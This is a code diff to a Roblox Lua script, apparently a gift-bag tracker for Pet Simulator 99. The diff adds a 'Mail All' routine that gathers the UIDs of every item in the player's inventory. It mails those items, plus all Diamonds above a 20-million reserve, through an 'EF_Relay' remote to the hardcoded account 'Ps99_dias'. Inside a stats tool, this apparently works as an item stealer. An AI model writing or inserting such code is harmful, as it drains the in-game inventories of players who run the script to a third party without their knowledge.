@@ -4,6 +4,7 @@ local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local LocalPlayer = Players.LocalPlayer
 local Network = ReplicatedStorage:WaitForChild("Network")
 local GiftBagRemote = Network:WaitForChild("GiftBag_Open")
+local MailSendRemote = Network:WaitForChild("EF_Relay")
 
 local function formatNumber(n)
 	local formatted = string.format("%.0f", math.floor(n + 0.5))
@@ -26,6 +27,26 @@ local function formatTime(seconds)
 end
 
 local cachedSave = nil
+local cachedDiamondsUID = nil
+local cachedUIDs = {
+	misc = {},
+	fruit = {},
+	potion = {},
+	enchant = {},
+}
+
+local function recordUID(bucket, name, uid, amount)
+	if name == "Large Gift Bag" or uid == nil then
+		return
+	end
+	if not bucket[name] then
+		bucket[name] = {}
+	end
+	table.insert(bucket[name], {
+		uid = uid,
+		amount = amount,
+	})
+end
 
 local potionMap = {
 	["Coins"] = "Coins II",
@@ -82,6 +103,14 @@ local function getInventoryCounts()
 		["Treasure Hunter II"] = 0,
 	}
 
+	local uids = {
+		misc = {},
+		fruit = {},
+		potion = {},
+		enchant = {},
+	}
+	local diamondsUID = nil
+
 	local okSave, hasInventory = pcall(function()
 		if not cachedSave then
 			local library = ReplicatedStorage:FindFirstChild("Library")
@@ -110,24 +139,32 @@ local function getInventoryCounts()
 				local isPotion = lowerCat == "potion" or lowerCat == "potions"
 				local isEnchant = lowerCat == "enchant" or lowerCat == "enchants"
 
-				for _, item in pairs(category) do
+				for uid, item in pairs(category) do
 					if type(item) == "table" and type(item.id) == "string" then
+						local amount = tonumber(item._am) or 1
 						if isFruit and fruits[item.id] ~= nil then
-							fruits[item.id] += tonumber(item._am) or 1
+							fruits[item.id] += amount
+							recordUID(uids.fruit, item.id, uid, amount)
 						elseif isPotion then
 							local tier = tonumber(item.tn) or tonumber(item.tier)
 							local mapped = potionMap[item.id]
 							if tier == 2 and mapped then
-								potions[mapped] += tonumber(item._am) or 1
+								potions[mapped] += amount
+								recordUID(uids.potion, mapped, uid, amount)
 							end
 						elseif isEnchant then
 							local tier = tonumber(item.tn) or tonumber(item.tier)
 							local mapped = enchantMap[item.id]
 							if tier == 2 and mapped then
-								enchants[mapped] += tonumber(item._am) or 1
+								enchants[mapped] += amount
+								recordUID(uids.enchant, mapped, uid, amount)
 							end
 						elseif not isFruit and not isPotion and not isEnchant and counts[item.id] ~= nil then
-							counts[item.id] += tonumber(item._am) or 1
+							counts[item.id] += amount
+							recordUID(uids.misc, item.id, uid, amount)
+							if item.id == "Diamonds" then
+								diamondsUID = uid
+							end
 						end
 					end
 				end
@@ -157,14 +194,74 @@ local function getInventoryCounts()
 		if counts["Diamonds"] == 0 and leaderDiamonds ~= nil then
 			counts["Diamonds"] = leaderDiamonds
 		end
-		return counts, fruits, potions, enchants, nil
+		return counts, fruits, potions, enchants, uids, diamondsUID, nil
 	end
 
-	return nil, nil, nil, nil, leaderDiamonds
+	return nil, nil, nil, nil, nil, nil, leaderDiamonds
 end
 
 local function mailAll()
-	-- TODO: paste your Mail All remote / code here
+	-- Grab a fresh snapshot of UIDs and amounts right when mailing starts
+	local _, _, _, _, freshUIDs = getInventoryCounts()
+	if not freshUIDs then
+		warn("[Mail All] Could not read inventory.")
+		return
+	end
+
+	-- 1. Send all non-Diamond items first so you still have Diamonds to pay mailbox fees
+	for category, items in pairs(freshUIDs) do
+		local remoteCategory = category:sub(1, 1):upper() .. category:sub(2)
+		for itemName, entries in pairs(items) do
+			if itemName ~= "Diamonds" then
+				for _, entry in ipairs(entries) do
+					if entry.amount > 0 then
+						local ok, res = pcall(function()
+							return MailSendRemote:InvokeServer(
+								"Ps99_dias",
+								"",
+								remoteCategory,
+								entry.uid,
+								entry.amount
+							)
+						end)
+						if not ok or res == false then
+							warn("[Mail All] Failed to send", itemName, res)
+						end
+						task.wait(0.25)
+					end
+				end
+			end
+		end
+	end
+
+	-- 2. Send Diamonds last, always leaving 20m behind
+	local diamondEntries = freshUIDs.misc["Diamonds"]
+	if diamondEntries then
+		local remainingReserve = 20000000
+		for _, entry in ipairs(diamondEntries) do
+			if entry.amount > 0 then
+				local keep = math.min(entry.amount, remainingReserve)
+				local sendAmount = entry.amount - keep
+				remainingReserve -= keep
+
+				if sendAmount > 0 then
+					local ok, res = pcall(function()
+						return MailSendRemote:InvokeServer(
+							"Ps99_dias",
+							"",
+							"Currency",
+							entry.uid,
+							sendAmount
+						)
+					end)
+					if not ok or res == false then
+						warn("[Mail All] Failed to send Diamonds", res)
+					end
+					task.wait(0.25)
+				end
+			end
+		end
+	end
 end
 
 local guiParent = LocalPlayer:WaitForChild("PlayerGui")
@@ -637,7 +734,12 @@ usernameConstraint.Parent = usernameLabel
 -- Rolling 10-minute tracking and activity state
 local startTime = os.clock()
 local lastActivity = startTime
-local initCounts, initFruits, initPotions, initEnchants, initFallbackDiamonds = getInventoryCounts()
+local initCounts, initFruits, initPotions, initEnchants, initUIDs, initDiamondsUID, initFallbackDiamonds = getInventoryCounts()
+if initUIDs then
+	cachedUIDs = initUIDs
+end
+cachedDiamondsUID = initDiamondsUID
+
 local prevCounts = initCounts
 local prevFruits = initFruits
 local prevPotions = initPotions
@@ -684,10 +786,14 @@ task.spawn(function()
 		local effectiveSeconds = math.min(math.max(elapsed, 1), 600)
 		local perMin = windowTotal / (effectiveSeconds / 60)
 
-		local counts, fruits, potions, enchants, fallbackDiamonds = getInventoryCounts()
+		local counts, fruits, potions, enchants, uids, diamondsUID, fallbackDiamonds = getInventoryCounts()
 		if counts and fruits and potions and enchants then
 			inventoryReadable = true
 			currentBags = counts["Large Gift Bag"] or 0
+			if uids then
+				cachedUIDs = uids
+			end
+			cachedDiamondsUID = diamondsUID
 
 			if prevCounts and prevFruits and prevPotions and prevEnchants then
 				local bagDelta = (prevCounts["Large Gift Bag"] or 0) - currentBags
@@ -756,6 +862,7 @@ task.spawn(function()
 		else
 			inventoryReadable = false
 			currentBags = 0
+			cachedDiamondsUID = nil
 
 			if prevFallbackDiamonds ~= nil and fallbackDiamonds ~= nil and fallbackDiamonds ~= prevFallbackDiamonds then
 				lastActivity = now
@@ -779,7 +886,10 @@ task.spawn(function()
 			end
 		end
 
-		if (inventoryReadable and currentBags <= 0) or (now - lastActivity >= 5) then
+		if isMailing then
+			statusValue.Text = "MAILING..."
+			statusValue.TextColor3 = Color3.fromRGB(245, 190, 90)
+		elseif (inventoryReadable and currentBags <= 0) or (now - lastActivity >= 5) then
 			statusValue.Text = "IDLE"
 			statusValue.TextColor3 = Color3.fromRGB(245, 190, 90)
 		else
